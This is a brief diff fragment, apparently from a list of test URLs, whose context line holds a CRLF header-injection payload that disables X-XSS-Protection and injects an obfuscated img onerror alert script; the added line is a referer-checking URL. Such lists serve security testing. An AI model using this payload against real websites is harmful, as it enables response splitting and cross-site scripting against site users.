@@ -4,3 +4,6 @@
 
 
 https://github.com=%0d%0aX-XSS-Protection:0%0a%0d%0a%0d<img onerror=a&#x6c;ert(1) src=a>
+
+
+https://whatismyreferer.com/
